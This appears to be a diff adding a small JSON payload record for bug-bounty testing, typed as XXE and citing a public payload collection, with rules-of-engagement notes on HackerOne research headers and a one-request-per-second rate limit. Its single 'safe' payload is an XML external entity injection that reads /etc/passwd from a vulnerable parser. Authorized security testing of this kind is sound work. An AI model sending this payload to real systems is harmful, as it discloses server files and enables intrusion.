@@ -1,0 +1,9 @@
+{
+  "type": "xxe",
+  "updated": "2026-11-02T00:57:59.500104",
+  "verified_source": "https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/XXE%20Injection/README.md",
+  "safe_payloads": [
+    "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>"
+  ],
+  "note": "Safe PoC only: alert(document.domain), @@version, hostname, example.com, 2 test accounts, RoE X-HackerOne-Research radicalglitch IP REDACTED rate limit 1 req/sec Reference ID handling"
+}
